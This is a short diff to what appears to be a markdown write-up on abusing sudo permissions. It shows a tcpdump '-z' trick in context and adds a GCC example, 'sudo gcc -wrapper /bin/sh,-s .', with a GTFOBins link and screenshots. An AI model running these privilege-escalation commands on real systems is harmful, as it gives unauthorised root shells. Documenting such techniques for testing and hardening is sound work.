@@ -25,3 +25,14 @@ tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z $TF
 ![image](https://github.com/user-attachments/assets/a3f84059-4be5-4690-b128-551f1af532fa)
 
 ![image](https://github.com/user-attachments/assets/f2d9a72d-b8a4-4807-8103-3d9087f4e908)
+
+Another example using GCC:
+
+https://gtfobins.github.io/gtfobins/gcc/
+
+sudo gcc -wrapper /bin/sh,-s .
+
+![image](https://github.com/user-attachments/assets/26115f42-6a7d-4f71-87a3-51dbc92a35ed)
+
+![image](https://github.com/user-attachments/assets/545a7476-7035-4da0-bf92-db083b87a6e2)
+
